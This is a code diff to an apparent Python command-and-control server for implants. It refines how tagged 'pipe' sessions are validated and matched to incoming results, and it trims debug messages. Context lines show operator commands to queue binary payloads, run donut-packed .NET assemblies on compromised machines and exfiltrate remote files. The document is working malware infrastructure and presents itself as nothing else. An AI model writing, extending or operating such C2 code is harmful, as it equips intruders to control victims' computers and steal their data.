@@ -1,4 +1,5 @@
 import http.server
+import re
 import ssl
 import struct
 import sys
@@ -250,9 +251,7 @@ def _extract_pipe_tag(path, base_path):
     if not path.startswith(prefix):
         return None
     tag = path[len(prefix):]
-    if tag == 'base':
-        return tag
-    if len(tag) == 8 and tag.isdigit():
+    if re.fullmatch(r"[A-Za-z0-9](?:[A-Za-z0-9-]{0,15})", tag):
         return tag
     return None
 
@@ -277,6 +276,27 @@ def _assign_pipe_session(ip, pipe_tag):
     session = Session(sid, ip, disp, pipe_tag=pipe_tag)
     SESSIONS[sid] = session
     return session, True
+
+
+def _resolve_results_session(ip, result_tag):
+    if result_tag != '':
+        return _assign_pipe_session(ip, result_tag)
+
+    tagged = [
+        s for s in SESSIONS.values()
+        if s.ip == ip and s.pipe_tag not in (None, '')
+    ]
+    if len(tagged) == 1:
+        return tagged[0], False
+    if len(tagged) > 1:
+        tagged.sort(key=lambda s: s.last_checkin, reverse=True)
+        return tagged[0], False
+
+    base = get_session_by_ip(ip, '')
+    if base is not None:
+        return base, False
+
+    return _assign_pipe_session(ip, result_tag)
 
 
 def _display_pipe_tag(pipe_tag):
@@ -573,7 +593,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
 
             client_ip = self.client_address[0]
             with SESSION_LOCK:
-                session, _ = _assign_pipe_session(client_ip, result_tag)
+                session, _ = _resolve_results_session(client_ip, result_tag)
             display = decoded if decoded else 'N/A'
             if session:
                 session.checkin()
@@ -676,7 +696,7 @@ def command_input_thread():
                 console.print("[grey74]  task <file>       - queue a .bin file by path[/]")
                 console.print("[grey74]  execasm [--remote] <exe> - donut .NET; --remote runs in cmd child (survives Environment.Exit)[/]")
                 console.print("[grey74]  download <path>   - exfil a remote file[/]")
-                console.print("[grey74]  debug [on/off/status] - toggle C2 request debug logging[/]")
+                console.print("[grey74]  debug [on/off/status] - toggle debug[/]")
                 console.print(f"[grey74]  presets: {', '.join(sorted(PRESETS.keys()))}[/]")
                 if MODULES:
                     console.print(f"[grey74]  modules: {', '.join(sorted(MODULES.keys()))}[/]")
@@ -749,7 +769,7 @@ def command_input_thread():
                     console.print("[-] Usage: debug [on|off|status]", style="red")
                     continue
                 state = 'on' if DEBUG_C2_PATHS else 'off'
-                console.print(f"[𝒊] Debug logging: {state}", style="grey50")
+                console.print(f"[𝒊] Debug: {state}", style="grey50")
                 continue
 
             elif base_cmd == 'reset':
